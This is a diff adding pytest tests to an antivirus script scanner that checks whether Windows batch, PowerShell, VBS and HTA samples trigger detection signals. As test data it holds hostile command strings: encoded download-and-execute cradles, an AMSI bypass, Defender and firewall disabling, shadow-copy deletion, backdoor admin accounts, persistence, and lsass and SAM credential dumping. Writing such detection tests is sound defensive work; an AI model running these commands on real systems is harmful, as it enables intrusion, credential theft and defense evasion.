@@ -534,3 +534,288 @@ def test_bat_single_redirect_script_dropper_is_flagged() -> None:
         r"echo reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Upd > b.bat" "\r\n"
     )
     assert "script_writes_script" in _signals(content, "drop.bat")
+
+
+# ---- 第三轮：PowerShell 参数简写、工具 .exe 后缀、凭据转储与新防御规则 ----
+
+def test_encoded_command_full_prefix_abbreviations_and_multiple_payloads() -> None:
+    import base64
+
+    payload = "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a')"
+    blob = base64.b64encode(payload.encode("utf-16-le")).decode("ascii")
+    for switch in ("-ec", "-en", "-enc", "-enco", "-encoded", "-encodedcom"):
+        signals = _signals(f"powershell.exe -NoProfile {switch} {blob}\n", "enc.ps1")
+        assert "ps_encoded_command" in signals, switch
+        assert {"ps_iex", "ps_download"} <= signals, switch
+
+    benign = base64.b64encode("Write-Output ok".encode("utf-16-le")).decode("ascii")
+    content = (
+        f"powershell -enc {benign}\n"
+        f"powershell -encoded {blob}\n"
+    )
+    signals = _signals(content, "multi.ps1")
+    assert "ps_encoded_command" in signals
+    assert {"ps_iex", "ps_download"} <= signals
+
+
+def test_encoded_command_split_into_many_fragments_is_merged() -> None:
+    import base64
+
+    payload = "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a')"
+    blob = base64.b64encode(payload.encode("utf-16-le")).decode("ascii")
+    parts = [blob[index:index + 20] for index in range(0, len(blob), 20)]
+    expression = " + ".join(f'"{part}"' for part in parts)
+    signals = _signals(f"powershell -EncodedCommand {expression}\n", "fragments.ps1")
+    assert "ps_encoded_command" in signals
+    assert {"ps_iex", "ps_download"} <= signals
+
+
+def test_iwr_and_irm_alias_download_are_detected() -> None:
+    for content in (
+        "iwr http://example.invalid/a.ps1 | iex\n",
+        "irm https://example.invalid/a | iex\n",
+    ):
+        assert {"ps_download", "ps_iex"} <= _signals(content, "alias.ps1")
+    assert "ps_download" not in _signals('Write-Output "iwr"\n', "no-download.ps1")
+
+
+def test_amsi_initialize_with_patch_action_is_bypass() -> None:
+    content = (
+        '$h = [Runtime.InteropServices.Marshal]::LoadLibrary("amsi.dll")\n'
+        "[Runtime.InteropServices.Marshal]::GetProcAddress($h, 'AmsiInitialize')\n"
+    )
+    assert "ps_amsi_bypass" in _signals(content, "amsi-init.ps1")
+    assert "ps_amsi_bypass" not in _signals('Write-Output "amsi.dll"\n', "amsi-name.ps1")
+
+
+def test_mppreference_expanded_disable_switches() -> None:
+    for switch in (
+        "-DisableArchiveScanning",
+        "-DisableEmailScanning",
+        "-DisableRemovableDriveScanning",
+        "-DisableScanningNetworkFiles",
+    ):
+        assert "ps_defender_exclusion" in _signals(
+            f"Set-MpPreference {switch} $true\n", "mp.ps1"
+        ), switch
+        assert "ps_defender_exclusion" not in _signals(
+            f"Set-MpPreference {switch} $false\n", "mp-ok.ps1"
+        ), switch
+
+
+def test_exe_suffixed_shadow_log_and_disk_tools_are_detected() -> None:
+    content = (
+        "@echo off\r\n"
+        "vssadmin.exe delete shadows /all /quiet\r\n"
+        "wmic.exe shadowcopy delete\r\n"
+        "wevtutil.exe cl Security\r\n"
+        "cipher.exe /w C:\\\r\n"
+        "wbadmin.exe delete catalog -quiet\r\n"
+    )
+    signals = _signals(content, "tools.bat")
+    assert {"destroy_shadow_copies", "defense_wevtutil_clear", "destroy_disk_format"} <= signals
+
+
+def test_exe_suffixed_account_commands_and_add_localgroup_member() -> None:
+    content = (
+        "@echo off\r\n"
+        "net.exe user backdoor P@ssw0rd /add\r\n"
+        "net1.exe localgroup administrators backdoor /add\r\n"
+    )
+    signals = _signals(content, "account.bat")
+    assert {"account_add", "account_password_set", "account_privilege_add"} <= signals
+    assert "account_privilege_add" in _signals(
+        'Add-LocalGroupMember -Group "Administrators" -Member "backdoor"\n', "add.ps1"
+    )
+    assert "account_privilege_add" in _signals(
+        'Add-LocalGroupMember -SID S-1-5-32-544 -Member "backdoor"\n', "add-sid.ps1"
+    )
+
+
+def test_sc_exe_service_and_powershell_temp_binarypath() -> None:
+    assert "persist_service_create" in _signals(
+        'sc.exe create Evsvc binPath= "%TEMP%\\ev.exe"\n', "svc.bat"
+    )
+    assert "persist_service_create" in _signals(
+        'New-Service -Name Ev -BinaryPathName "$env:TEMP\\ev.exe"\n', "svc.ps1"
+    )
+    assert "persist_service_create" not in _signals(
+        'New-Service -Name Demo -BinaryPathName "C:\\Program Files\\App\\svc.exe"\n',
+        "svc-ok.ps1",
+    )
+
+
+def test_scheduled_task_nt_authority_and_ps_env_temp_payload() -> None:
+    content = (
+        'schtasks /create /tn Upd /tr "powershell -w hidden -enc SQBFAFgA" '
+        '/ru "NT AUTHORITY\\SYSTEM" /sc onstart\r\n'
+    )
+    assert {"schtasks_create", "schtasks_payload", "schtasks_system"} <= _signals(
+        content, "task.bat"
+    )
+    assert "schtasks_payload" in _signals(
+        'schtasks /create /tn Upd /tr "powershell $env:TEMP\\x.ps1" /sc onlogon\r\n',
+        "task-env.bat",
+    )
+    assert {"schtasks_create", "schtasks_system"} <= _signals(
+        'Register-ScheduledTask -TaskName Upd -Action $a -User "NT AUTHORITY\\SYSTEM"\n',
+        "task.ps1",
+    )
+
+
+def test_full_hive_file_association_hijack_and_new_progids() -> None:
+    content = (
+        'Set-ItemProperty -Path "Registry::HKEY_CLASSES_ROOT\\txtfile\\shell\\open\\command" '
+        '-Value "wscript.exe C:\\a.vbs"\n'
+    )
+    assert "file_association_hijack" in _signals(content, "assoc.ps1")
+    assert "file_association_hijack" in _signals(
+        'reg add "HKCR\\vbsfile\\shell\\open\\command" /ve /d "powershell -enc AAA" /f\r\n',
+        "assoc.bat",
+    )
+    assert "file_association_hijack" not in _signals(
+        'Get-ItemProperty "Registry::HKEY_CLASSES_ROOT\\txtfile\\shell\\open\\command"\n',
+        "query.ps1",
+    )
+
+
+def test_wmi_active_script_consumer_and_binding_are_persistence() -> None:
+    for token in ("ActiveScriptEventConsumer", "__FilterToConsumerBinding"):
+        content = f'Set c = GetObject("winmgmts:").Get("{token}")\n'
+        assert "persist_wmi_event" in _signals(content, "wmi.vbs"), token
+
+
+def test_single_core_process_kill_flagged_but_single_svchost_not() -> None:
+    assert "defense_process_kill_critical" in _signals(
+        "@echo off\r\ntaskkill /f /im lsass.exe\r\n", "kill-core.bat"
+    )
+    assert "defense_process_kill_critical" not in _signals(
+        "@echo off\r\ntaskkill /f /im svchost.exe\r\n", "kill-svchost.bat"
+    )
+    assert "defense_process_kill_critical" in _signals(
+        "@echo off\r\ntaskkill /f /im svchost.exe\r\ntaskkill /f /im services.exe\r\n",
+        "kill-batch.bat",
+    )
+
+
+def test_utf16be_base64_payload_is_decoded() -> None:
+    import base64
+
+    payload = "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a')"
+    blob = base64.b64encode(payload.encode("utf-16-be")).decode("ascii")
+    signals = _signals(f"[Convert]::FromBase64String('{blob}')\n", "be.ps1")
+    assert {"ps_frombase64", "ps_iex", "ps_download"} <= signals
+
+
+def test_credential_dump_patterns_and_benign_exclusions() -> None:
+    positives = (
+        "rundll32 comsvcs.dll, MiniDump 123 lsass.dmp full",
+        "procdump.exe -ma lsass.exe lsass.dmp",
+        "reg save HKLM\\SAM C:\\sam.hiv",
+        'ntdsutil "ac i ntds" "ifm" "create full c:\\temp" q q',
+        "Invoke-Mimikatz -DumpCreds",
+    )
+    for content in positives:
+        assert "credential_dump" in _signals(content, "dump.bat"), content
+    for content in (
+        "procdump.exe -ma notepad.exe notepad.dmp",
+        "reg save HKLM\\Software C:\\sw.hiv",
+        "tasklist | findstr lsass",
+    ):
+        assert "credential_dump" not in _signals(content, "benign.bat"), content
+
+
+def test_defender_registry_tamper_and_benign_zero_value() -> None:
+    positives = (
+        '@echo off\r\nreg add "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender" '
+        "/v DisableAntiSpyware /t REG_DWORD /d 1 /f\r\n",
+        "Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' "
+        "-Name 'DisableAntiSpyware' -Value $true\n",
+        '@echo off\r\nreg add "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths" '
+        "/v C:\\tools /d 0 /f\r\n",
+        '@echo off\r\nreg add "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender" '
+        "/v SpynetReporting /t REG_DWORD /d 0 /f\r\n",
+        '@echo off\r\nreg add "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender" '
+        "/v SubmitSamplesConsent /t REG_DWORD /d 2 /f\r\n",
+    )
+    for content in positives:
+        assert "defense_defender_registry" in _signals(content, "defender.bat"), content
+    negatives = (
+        '@echo off\r\nreg add "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender" '
+        "/v DisableAntiSpyware /t REG_DWORD /d 0 /f\r\n",
+        "Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' "
+        "-Name 'DisableAntiSpyware' -Value $false\n",
+        'Get-ItemProperty "HKLM:\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths"\n',
+    )
+    for content in negatives:
+        assert "defense_defender_registry" not in _signals(content, "benign.ps1"), content
+
+
+def test_firewall_registry_disable_and_enable_not_flagged() -> None:
+    path = (
+        r"HKLM\SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters"
+        r"\FirewallPolicy\StandardProfile"
+    )
+    assert "defense_firewall_disable" in _signals(
+        f'reg add "{path}" /v EnableFirewall /t REG_DWORD /d 0 /f\r\n', "fw.bat"
+    )
+    assert "defense_firewall_disable" not in _signals(
+        f'reg add "{path}" /v EnableFirewall /t REG_DWORD /d 1 /f\r\n', "fw-ok.bat"
+    )
+
+
+def test_defender_registry_tamper_is_line_scoped_and_handles_ps_continuation() -> None:
+    # 下一行无关的 /d 1 不能和上一行「写回 0」拼成误报
+    content = (
+        '@echo off\r\n'
+        'reg add "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender" '
+        "/v DisableAntiSpyware /t REG_DWORD /d 0 /f\r\n"
+        'reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" '
+        "/v Upd /t REG_DWORD /d 1 /f\r\n"
+    )
+    assert "defense_defender_registry" not in _signals(content, "crossline.bat")
+    # PowerShell 反引号续行应合并为同一逻辑行后命中
+    continuation = (
+        "Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' `\n"
+        "  -Name DisableAntiSpyware `\n"
+        "  -Value $true\n"
+    )
+    assert "defense_defender_registry" in _signals(continuation, "multiline.ps1")
+    # shell.RegWrite 写法在持久化规则中仍然覆盖
+    vbs = (
+        'Set sh = CreateObject("WScript.Shell")\r\n'
+        'sh.RegWrite "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Upd", "C:\\x.vbs"\r\n'
+    )
+    assert "persist_run_key" in _signals(vbs, "run.vbs")
+
+
+def test_eval_decode_only_when_decoded_result_executes() -> None:
+    assert "obf_eval_decode" in _signals(
+        '<html><script>eval(atob("YWxlcnQoMSk="));</script></html>', "x.hta"
+    )
+    assert "obf_eval_decode" not in _signals(
+        '<html><script>var x = atob("aGVsbG8=");</script></html>', "ok.hta"
+    )
+
+
+def test_round3_rules_rust_and_python_parity() -> None:
+    if not _rust_script_ready():
+        pytest.skip("Rust dreamav-core script.scan 尚未构建")
+    samples = (
+        ("powershell -ec " + "A" * 60, "enc.ps1"),
+        ("iwr http://example.invalid/a | iex", "alias.ps1"),
+        ("sc.exe create Ev binPath= \"%TEMP%\\ev.exe\"", "svc.bat"),
+        ("rundll32 comsvcs.dll, MiniDump 123 lsass.dmp full", "dump.bat"),
+        ("taskkill /f /im lsass.exe", "kill.bat"),
+        (
+            'reg add "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender" '
+            "/v DisableAntiSpyware /t REG_DWORD /d 1 /f",
+            "defender.bat",
+        ),
+        ('<html><script>eval(atob("YWxlcnQoMSk="));</script></html>', "eval.hta"),
+    )
+    for text, name in samples:
+        rust_result = scripts.analyze(text.encode("utf-8"), name)
+        py_result = scripts._analyze_python_text(text, rust_result.kind)
+        assert rust_result.signals == py_result.signals, (name, rust_result.signals, py_result.signals)
+        assert rust_result.score == py_result.score, name
